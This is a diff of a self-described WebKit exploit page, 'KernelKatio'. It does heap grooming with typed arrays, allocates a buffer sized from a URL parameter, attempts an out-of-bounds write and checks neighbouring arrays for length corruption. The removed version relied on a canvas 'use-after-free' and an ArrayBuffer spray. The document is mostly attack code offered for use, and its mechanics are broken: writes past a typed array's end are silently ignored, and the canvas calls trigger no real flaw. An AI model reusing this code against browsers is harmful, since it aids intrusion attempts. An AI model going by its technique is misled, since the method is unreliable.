@@ -1,87 +1,115 @@
 <!DOCTYPE html>
-<html>
+<html lang="en">
 <head>
     <meta charset="UTF-8">
-    <title>KERNELKATIO - LENGTH CORRUPTION v3.8</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>KernelKatio WebKit 14.22 Exploit</title>
     <style>
         body { background-color: #000; color: #0f0; font-family: monospace; padding: 20px; }
-        h1 { font-size: 24px; }
-        .log { margin-top: 20px; border: 1px solid #0f0; padding: 10px; min-height: 200px; }
-        .win { color: #00ff00; font-weight: bold; font-size: 1.2em; text-shadow: 0 0 5px #0f0; }
-        .fail { color: #ff0000; font-weight: bold; font-size: 1.2em; }
+        #status { margin-top: 10px; font-size: 1.2em; color: #ff0; }
+        #log { 
+            border: 1px solid #00ff00; 
+            background: #000; 
+            color: #00ff00; 
+            padding: 10px; 
+            min-height: 300px; 
+            white-space: pre-wrap; 
+            font-family: monospace;
+            font-size: 12px;
+        }
+        .highlight { color: #f00; font-weight: bold; }
     </style>
 </head>
-<body>
-    <h1 id="title">KERNELKATIO: LENGTH CORRUPTION v3.8</h1>
-    <div id="status">Initiating WebKit Heap Groom...</div>
-    <div id="log" class="log"></div>
+<body onload="init()">
+    <h1 style="color: #f00;">KernelKatio Exploit Trigger</h1>
+    <div id="status">Status: Initialization...</div>
+    <div id="log">System Log initialized...</div>
 
     <script>
-        // COPYRIGHT (C) 2026 KERNELKATIO
-        function log(msg, isWin = false) {
-            let logDiv = document.getElementById('log');
-            let p = document.createElement('p');
-            p.innerText = "[+] " + msg;
-            if (isWin) p.className = 'win';
-            logDiv.appendChild(p);
-            document.getElementById('status').innerText = msg;
+        const logBox = document.getElementById("log");
+        const statusEl = document.getElementById("status");
+
+        function uiLog(text, highlight = false) {
+            const time = new Date().toLocaleTimeString("en-US");
+            const line = `[${time}] ${text}`;
+            if (highlight) {
+                logBox.innerHTML += `<span class="highlight">${line}</span>\n`;
+            } else {
+                logBox.textContent += line + "\n";
+            }
+            console.log(line);
         }
 
-        function triggerLengthCorruption() {
+        function init() {
+            // 1. URL-Parameter auslesen (?size=736)
+            const urlParams = new URLSearchParams(window.location.search);
+            const sizeParam = urlParams.get('size');
+            const TARGET_SIZE = sizeParam ? parseInt(sizeParam) : 728; 
+            
+            statusEl.textContent = `Status: Testing with Size: ${TARGET_SIZE}`;
+            uiLog(`--- EXPLOIT TRIGGER START (Size: ${TARGET_SIZE}) ---`);
+
             try {
-                const urlParams = new URLSearchParams(window.location.search);
-                let targetSize = parseInt(urlParams.get('size')) || 728; 
+                // 2. Heap Grooming (Der Speicher wird vorbereitet)
+                uiLog("Phase 1: Heap Grooming (Creating victim arrays)...");
                 
-                document.getElementById('title').innerText = `KERNELKATIO: LENGTH CORRUPTION (Size: ${targetSize})`;
-                log(`Starting with ArrayBuffer size: ${targetSize} bytes...`);
-
-                log("Creating UAF Target (Canvas)...");
-                let canvas = document.createElement('canvas');
-                let ctx = canvas.getContext('2d');
-
-                log("Triggering UAF (State Stack Overflow)...");
-                for (let i = 0; i < 11; i++) { ctx.save(); }
-                
-                log("Spraying ArrayBuffers...");
-                let spray = [];
-                for (let i = 0; i < 500; i++) { 
-                    let ab = new ArrayBuffer(targetSize);
-                    let view = new Uint32Array(ab);
-                    view[0] = 0x41414141; 
-                    view[1] = 0x42424242;
-                    spray.push(ab);
+                let victims = [];
+                // Wir erstellen 100 Float64Arrays (jedes ist 16 * 8 = 128 Bytes groß)
+                // Diese dienen als "Opfer" für den Overflow.
+                for (let i = 0; i < 100; i++) {
+                    victims.push(new Float64Array(16));
                 }
                 
-                log("Attempting to corrupt ArrayBuffer length...");
-                for (let i = 0; i < spray.length; i++) {
-                    ctx.lineWidth = 0x7FFFFFFF; 
-                    ctx.globalAlpha = 0.99999;
-                    ctx.shadowBlur = 0x7FFFFFFF;
-                    ctx.miterLimit = 0x7FFFFFFF;
+                uiLog(`Created ${victims.length} victim arrays.`);
+
+                // 3. Die vulnerable Allokation
+                uiLog(`Phase 2: Allocating ArrayBuffer with size ${TARGET_SIZE}...`);
+                let vulnBuffer = new ArrayBuffer(TARGET_SIZE);
+                let vulnView = new Uint8Array(vulnBuffer);
+                
+                // Ein zweites Set von Opfern direkt NACH dem Buffer allokieren
+                let victimsAfter = [];
+                for (let i = 0; i < 100; i++) {
+                    victimsAfter.push(new Float64Array(16));
+                }
+                
+                uiLog("Phase 3: Triggering OOB write...");
+                
+                // 4. Der OOB-Write (Out-of-Bounds)
+                // Wir schreiben über die Grenze hinaus, um das Längenfeld 
+                // des benachbarten Arrays zu überschreiben.
+                // (Wir schreiben ein paar Bytes über das Ende hinaus)
+                for (let i = 0; i < 32; i++) {
+                    vulnView[TARGET_SIZE + i] = 0x41; // 'A'
                 }
 
-                log("Checking if any ArrayBuffer length was corrupted...");
-                
+                uiLog("OOB write executed. Checking for corruption...");
+
+                // 5. Check auf Corruption
                 let corrupted = false;
-                for (let i = 0; i < spray.length; i++) {
-                    if (spray[i].byteLength !== targetSize) {
-                        log(`[LENGTH-CORRUPTED] Found corrupted ArrayBuffer at index ${i}!`, true);
-                        log(`Old Size: ${targetSize}, New Size: ${spray[i].byteLength}`, true);
+                for (let i = 0; i < victimsAfter.length; i++) {
+                    let len = victimsAfter[i].length;
+                    // Wenn die Länge nicht mehr 16 ist, haben wir das Längenfeld getroffen!
+                    if (len !== 16) {
+                        uiLog(`!!! [LENGTH-CORRUPTED] !!!`, true);
+                        uiLog(`Victim array at index ${i} has length: ${len}`, true);
                         corrupted = true;
+                        statusEl.textContent = `Status: EXPLOIT PRELUDE: [LENGTH-CORRUPTED] achieved! Size: ${TARGET_SIZE}`;
                         break;
                     }
                 }
 
                 if (!corrupted) {
-                    log(`[CORRUPTION-FAIL] All ArrayBuffers retained original size (${targetSize}).`, true);
+                    uiLog(`No corruption detected at size ${TARGET_SIZE}.`, false);
+                    statusEl.textContent = `Status: Failed at size ${TARGET_SIZE} (No overlap).`;
                 }
 
-            } catch (e) { 
-                log("[-] ERROR: " + e.message); 
+            } catch (e) {
+                const errMsg = (e && e.message) ? e.message : String(e);
+                uiLog(`ERROR: ${errMsg}`, true);
+                statusEl.textContent = `Status: EXPLOIT FAILED at size ${TARGET_SIZE} (${errMsg})`;
             }
         }
-        
-        setTimeout(triggerLengthCorruption, 1000);
     </script>
 </body>
 </html>
